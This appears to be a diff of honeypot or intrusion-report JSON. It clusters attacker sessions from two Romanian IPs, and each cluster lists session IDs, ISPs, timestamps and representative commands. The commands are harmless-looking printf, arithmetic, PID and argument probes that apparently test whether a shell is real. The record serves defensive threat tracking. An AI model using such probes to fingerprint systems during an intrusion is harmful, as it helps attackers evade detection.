-        "sh -c 'f_check_3cd8c1a81eb0567d030b0537939bf190() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_3cd8c1a81eb0567d030b0537939bf190_small_function'\"'\"' \"$1|$#\"; }; f_check_3cd8c1a81eb0567d030b0537939bf190 '\"'\"'check_3cd8c1a81eb0567d030b0537939bf190_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_small_control'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_70539177d968aa475134a100921beef2_small_control' 'check_70539177d968aa475134a100921beef2'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_small_math'\"'\"' \"$((840*573+44))\"'",
+        "(840*573+44",
+        "printf '\\n%s|%s\\n' 'check_70539177d968aa475134a100921beef2_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_70539177d968aa475134a100921beef2_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_70539177d968aa475134a100921beef2_arg1'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_70539177d968aa475134a100921beef2_arg1' 'check_70539177d968aa475134a100921beef2_arg2'; printf '\\n%s|%s\\n' 'check_70539177d968aa475134a100921beef2_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_70539177d968aa475134a100921beef2() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_70539177d968aa475134a100921beef2_small_function'\"'\"' \"$1|$#\"; }; f_check_70539177d968aa475134a100921beef2 '\"'\"'check_70539177d968aa475134a100921beef2_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-d95e57ceccf9",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-1730ac9c2d0a",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:18:13.470878Z"
+          "timestamp": "2026-12-25T06:13:49.511228Z"
         }
       ]
     },
@@ -514,31 +540,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "2fbb2514129e8902",
+      "sequence_hash": "4ea89656e784da1b",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_small_control'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_61cde63b04a568c6c81efc2d8d1bab82_small_control' 'check_61cde63b04a568c6c81efc2d8d1bab82'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_small_math'\"'\"' \"$((113*471+12))\"'",
-        "(113*471+12",
-        "printf '\\n%s|%s\\n' 'check_61cde63b04a568c6c81efc2d8d1bab82_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_61cde63b04a568c6c81efc2d8d1bab82_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_arg1'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_61cde63b04a568c6c81efc2d8d1bab82_arg1' 'check_61cde63b04a568c6c81efc2d8d1bab82_arg2'; printf '\\n%s|%s\\n' 'check_61cde63b04a568c6c81efc2d8d1bab82_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_61cde63b04a568c6c81efc2d8d1bab82() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_small_function'\"'\"' \"$1|$#\"; }; f_check_61cde63b04a568c6c81efc2d8d1bab82 '\"'\"'check_61cde63b04a568c6c81efc2d8d1bab82_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_small_control'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_ab53db454ec1b0ff14ff0595b1c73adc_small_control' 'check_ab53db454ec1b0ff14ff0595b1c73adc'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_small_math'\"'\"' \"$((989*638+16))\"'",
+        "(989*638+16",
+        "printf '\\n%s|%s\\n' 'check_ab53db454ec1b0ff14ff0595b1c73adc_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_ab53db454ec1b0ff14ff0595b1c73adc_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_arg1'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_ab53db454ec1b0ff14ff0595b1c73adc_arg1' 'check_ab53db454ec1b0ff14ff0595b1c73adc_arg2'; printf '\\n%s|%s\\n' 'check_ab53db454ec1b0ff14ff0595b1c73adc_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_ab53db454ec1b0ff14ff0595b1c73adc() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_small_function'\"'\"' \"$1|$#\"; }; f_check_ab53db454ec1b0ff14ff0595b1c73adc '\"'\"'check_ab53db454ec1b0ff14ff0595b1c73adc_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-b6d0bc9b6c79",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-47ab56ad4028",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:19:41.850029Z"
+          "timestamp": "2026-12-25T06:15:37.172927Z"
         }
       ]
     },
@@ -551,31 +577,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "1e39937a72e1123d",
+      "sequence_hash": "e84e4d36f7db9083",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_small_control'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_d6024583a87d9917c0f1c9149630cce1_small_control' 'check_d6024583a87d9917c0f1c9149630cce1'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_small_math'\"'\"' \"$((949*949+79))\"'",
-        "(949*949+79",
-        "printf '\\n%s|%s\\n' 'check_d6024583a87d9917c0f1c9149630cce1_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_d6024583a87d9917c0f1c9149630cce1_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_arg1'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_d6024583a87d9917c0f1c9149630cce1_arg1' 'check_d6024583a87d9917c0f1c9149630cce1_arg2'; printf '\\n%s|%s\\n' 'check_d6024583a87d9917c0f1c9149630cce1_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_d6024583a87d9917c0f1c9149630cce1() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_small_function'\"'\"' \"$1|$#\"; }; f_check_d6024583a87d9917c0f1c9149630cce1 '\"'\"'check_d6024583a87d9917c0f1c9149630cce1_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_small_control'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_060184fa4fb3c80a1d8696914a984f81_small_control' 'check_060184fa4fb3c80a1d8696914a984f81'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_small_math'\"'\"' \"$((541*349+83))\"'",
+        "(541*349+83",
+        "printf '\\n%s|%s\\n' 'check_060184fa4fb3c80a1d8696914a984f81_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_060184fa4fb3c80a1d8696914a984f81_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_arg1'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_060184fa4fb3c80a1d8696914a984f81_arg1' 'check_060184fa4fb3c80a1d8696914a984f81_arg2'; printf '\\n%s|%s\\n' 'check_060184fa4fb3c80a1d8696914a984f81_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_060184fa4fb3c80a1d8696914a984f81() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_small_function'\"'\"' \"$1|$#\"; }; f_check_060184fa4fb3c80a1d8696914a984f81 '\"'\"'check_060184fa4fb3c80a1d8696914a984f81_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-aafe09daab0a",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-d2814e19935b",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:21:06.307206Z"
+          "timestamp": "2026-12-25T06:17:23.899367Z"
         }
       ]
     },
@@ -588,31 +614,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "45b2eda4c2a1b7c4",
+      "sequence_hash": "d1593d0b8797b134",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_small_control'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_eaca8393aafdaf24fc04f9b78083c9e6_small_control' 'check_eaca8393aafdaf24fc04f9b78083c9e6'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_small_math'\"'\"' \"$((287*981+64))\"'",
-        "(287*981+64",
-        "printf '\\n%s|%s\\n' 'check_eaca8393aafdaf24fc04f9b78083c9e6_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_eaca8393aafdaf24fc04f9b78083c9e6_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_arg1'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_eaca8393aafdaf24fc04f9b78083c9e6_arg1' 'check_eaca8393aafdaf24fc04f9b78083c9e6_arg2'; printf '\\n%s|%s\\n' 'check_eaca8393aafdaf24fc04f9b78083c9e6_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_eaca8393aafdaf24fc04f9b78083c9e6() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_small_function'\"'\"' \"$1|$#\"; }; f_check_eaca8393aafdaf24fc04f9b78083c9e6 '\"'\"'check_eaca8393aafdaf24fc04f9b78083c9e6_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_small_control'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_5e04b1c571c3bb9b78f66f03819afd22_small_control' 'check_5e04b1c571c3bb9b78f66f03819afd22'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_small_math'\"'\"' \"$((141*915+13))\"'",
+        "(141*915+13",
+        "printf '\\n%s|%s\\n' 'check_5e04b1c571c3bb9b78f66f03819afd22_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_5e04b1c571c3bb9b78f66f03819afd22_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_arg1'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_5e04b1c571c3bb9b78f66f03819afd22_arg1' 'check_5e04b1c571c3bb9b78f66f03819afd22_arg2'; printf '\\n%s|%s\\n' 'check_5e04b1c571c3bb9b78f66f03819afd22_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_5e04b1c571c3bb9b78f66f03819afd22() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_small_function'\"'\"' \"$1|$#\"; }; f_check_5e04b1c571c3bb9b78f66f03819afd22 '\"'\"'check_5e04b1c571c3bb9b78f66f03819afd22_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-d6bd8ed8c1f1",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-dd16233e35bb",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:22:30.007215Z"
+          "timestamp": "2026-12-25T06:20:50.364809Z"
         }
       ]
     },
@@ -625,31 +651,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "c1c168144b32de8e",
+      "sequence_hash": "4642482f73ab7bb6",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_small_control'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_9bcba9839d97e11892a4919cabe72e3f_small_control' 'check_9bcba9839d97e11892a4919cabe72e3f'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_small_math'\"'\"' \"$((4*783+17))\"'",
-        "(4*783+17",
-        "printf '\\n%s|%s\\n' 'check_9bcba9839d97e11892a4919cabe72e3f_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_9bcba9839d97e11892a4919cabe72e3f_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_arg1'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_9bcba9839d97e11892a4919cabe72e3f_arg1' 'check_9bcba9839d97e11892a4919cabe72e3f_arg2'; printf '\\n%s|%s\\n' 'check_9bcba9839d97e11892a4919cabe72e3f_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_9bcba9839d97e11892a4919cabe72e3f() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_small_function'\"'\"' \"$1|$#\"; }; f_check_9bcba9839d97e11892a4919cabe72e3f '\"'\"'check_9bcba9839d97e11892a4919cabe72e3f_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_small_control'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_c592f61693f03f58ef1542a57a29d63f_small_control' 'check_c592f61693f03f58ef1542a57a29d63f'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_small_math'\"'\"' \"$((729*566+42))\"'",
+        "(729*566+42",
+        "printf '\\n%s|%s\\n' 'check_c592f61693f03f58ef1542a57a29d63f_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_c592f61693f03f58ef1542a57a29d63f_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_arg1'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_c592f61693f03f58ef1542a57a29d63f_arg1' 'check_c592f61693f03f58ef1542a57a29d63f_arg2'; printf '\\n%s|%s\\n' 'check_c592f61693f03f58ef1542a57a29d63f_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_c592f61693f03f58ef1542a57a29d63f() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_small_function'\"'\"' \"$1|$#\"; }; f_check_c592f61693f03f58ef1542a57a29d63f '\"'\"'check_c592f61693f03f58ef1542a57a29d63f_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-e9d396be6045",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-3f266d3a1efc",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:23:53.444601Z"
+          "timestamp": "2026-12-25T06:22:33.680438Z"
         }
       ]
     },
@@ -662,31 +688,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "aa22391b34f3fed4",
+      "sequence_hash": "3fad5826822d7e8a",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_control'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_control' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_math'\"'\"' \"$((669*618+14))\"'",
-        "(669*618+14",
-        "printf '\\n%s|%s\\n' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_arg1'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_arg1' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_arg2'; printf '\\n%s|%s\\n' 'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_adf82cfee1cb3f3a93f31f8d8f724ccb() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_small_function'\"'\"' \"$1|$#\"; }; f_check_adf82cfee1cb3f3a93f31f8d8f724ccb '\"'\"'check_adf82cfee1cb3f3a93f31f8d8f724ccb_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_control'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_control' 'check_f62c5c9667f932a87cab5d8e36a6e1ae'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_math'\"'\"' \"$((210*910+68))\"'",
+        "(210*910+68",
+        "printf '\\n%s|%s\\n' 'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_arg1'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_positional'\"'\"' \"$#|$1|$2\"'",
+        "set -- 'check_f62c5c9667f932a87cab5d8e36a6e1ae_arg1' 'check_f62c5c9667f932a87cab5d8e36a6e1ae_arg2'; printf '\\n%s|%s\\n' 'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_positional' \"$#|$1|$2\"",
+        "sh -c 'f_check_f62c5c9667f932a87cab5d8e36a6e1ae() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_small_function'\"'\"' \"$1|$#\"; }; f_check_f62c5c9667f932a87cab5d8e36a6e1ae '\"'\"'check_f62c5c9667f932a87cab5d8e36a6e1ae_function_value'\"'\"''"
       ],
       "members": [
         {
-          "session_id": "IR-372c2114b2ed",
-          "src_ip": "2.57.122.150",
+          "session_id": "IR-f4cb4b93e9d4",
+          "src_ip": "92.118.39.71",
           "country": "RO",
-          "isp": "TECHOFF SRV LIMITED",
+          "isp": "DMZHOST",
           "command_count": 42,
-          "timestamp": "2026-12-25T00:25:17.084827Z"
+          "timestamp": "2026-12-25T06:24:17.207824Z"
         }
       ]
     },
@@ -699,31 +725,31 @@
       "matched_campaigns": [],
       "session_count": 1,
       "unique_ips": [
-        "2.57.122.150"
+        "92.118.39.71"
       ],
       "unique_ip_count": 1,
-      "sequence_hash": "0d562301ade002bc",
+      "sequence_hash": "a5efb5f0c6cc381a",
       "ttps": [],
       "representative_commands": [
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_small_control'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919'\"'\"''",
-        "printf '\\n%s|%s\\n' 'check_15347c4c446f44f887fd26439bf9d919_small_control' 'check_15347c4c446f44f887fd26439bf9d919'",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_small_math'\"'\"' \"$((444*109+94))\"'",
-        "(444*109+94",
-        "printf '\\n%s|%s\\n' 'check_15347c4c446f44f887fd26439bf9d919_small_math' \")\"",
-        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_small_pid'\"'\"' \"$$\"'",
-        "printf '\\n%s|%s\\n' 'check_15347c4c446f44f887fd26439bf9d919_small_pid' \"$$\"",
-        "sh -c 'set -- '\"'\"'check_15347c4c446f44f887fd26439bf9d919_arg1'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_small_positional'\"'\"' \"$#|$1|$2\"'",
-        "set -- 'check_15347c4c446f44f887fd26439bf9d919_arg1' 'check_15347c4c446f44f887fd26439bf9d919_arg2'; printf '\\n%s|%s\\n' 'check_15347c4c446f44f887fd26439bf9d919_small_positional' \"$#|$1|$2\"",
-        "sh -c 'f_check_15347c4c446f44f887fd26439bf9d919() { printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_15347c4c446f44f887fd26439bf9d919_small_function'\"'\"' \"$1|$#\"; }; f_check_15347c4c446f44f887fd26439bf9d919 '\"'\"'check_15347c4c446f44f887fd26439bf9d919_function_value'\"'\"''"
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_small_control'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634'\"'\"''",
+        "printf '\\n%s|%s\\n' 'check_f8314d4db7dc1d8753899d014ee39634_small_control' 'check_f8314d4db7dc1d8753899d014ee39634'",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_small_math'\"'\"' \"$((727*961+3))\"'",
+        "(727*961+3",
+        "printf '\\n%s|%s\\n' 'check_f8314d4db7dc1d8753899d014ee39634_small_math' \")\"",
+        "sh -c 'printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_small_pid'\"'\"' \"$$\"'",
+        "printf '\\n%s|%s\\n' 'check_f8314d4db7dc1d8753899d014ee39634_small_pid' \"$$\"",
+        "sh -c 'set -- '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_arg1'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_arg2'\"'\"'; printf '\"'\"'\\n%s|%s\\n'\"'\"' '\"'\"'check_f8314d4db7dc1d8753899d014ee39634_small_positional'\"'\"' \"$#|$1|$2\"'",
